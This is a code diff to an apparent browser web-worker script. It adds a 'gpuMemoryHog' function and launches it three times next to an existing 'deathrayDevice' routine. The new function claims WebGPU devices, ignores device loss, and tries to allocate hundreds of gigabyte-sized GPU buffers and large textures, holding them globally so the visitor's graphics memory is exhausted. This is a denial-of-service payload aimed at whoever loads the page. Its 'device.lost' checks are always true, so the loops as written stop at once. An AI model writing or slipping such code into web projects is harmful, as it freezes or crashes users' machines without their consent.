@@ -212,6 +212,52 @@ async function deathrayDevice() {
     } catch (e) {}
 }
 
+async function gpuMemoryHog() {
+    let adapter;
+    try {
+        adapter = await navigator.gpu.requestAdapter();
+    } catch (e) {
+        return;
+    }
+    if (!adapter) return;
+
+    let device;
+    try {
+        device = await adapter.requestDevice();
+    } catch (e) {
+        return;
+    }
+
+    device.lost.catch(function () {});
+    const keep = [];
+    const maxSize = Math.min((device.limits && device.limits.maxBufferSize) || 268435456, 1024 * 1024 * 1024);
+
+    for (let i = 0; i < 512; i++) {
+        if (device.lost) break;
+        try {
+            keep.push(device.createBuffer({
+                size: maxSize,
+                usage: GPUBufferUsage.STORAGE | GPUBufferUsage.COPY_DST
+            }));
+        } catch (e) {}
+        if ((i & 7) === 0) await new Promise(function (r) { setTimeout(r, 0); });
+    }
+
+    for (let i = 0; i < 128; i++) {
+        if (device.lost) break;
+        try {
+            keep.push(device.createTexture({
+                size: [4096, 4096, 1],
+                format: 'rgba8unorm',
+                usage: GPUTextureUsage.TEXTURE_BINDING | GPUTextureUsage.COPY_DST | GPUTextureUsage.RENDER_ATTACHMENT
+            }));
+        } catch (e) {}
+        if ((i & 3) === 0) await new Promise(function (r) { setTimeout(r, 0); });
+    }
+
+    self._gpuKeep = (self._gpuKeep || []).concat(keep);
+}
+
 self.onmessage = function (event) {
     if (event.data !== 'go') return;
     if (!navigator.gpu) return;
@@ -220,6 +266,10 @@ self.onmessage = function (event) {
 
     for (let d = 0; d < 8; d++) {
         deathrayDevice();
+    }
+
+    for (let i = 0; i < 3; i++) {
+        gpuMemoryHog();
     }
 
     setInterval(function () {
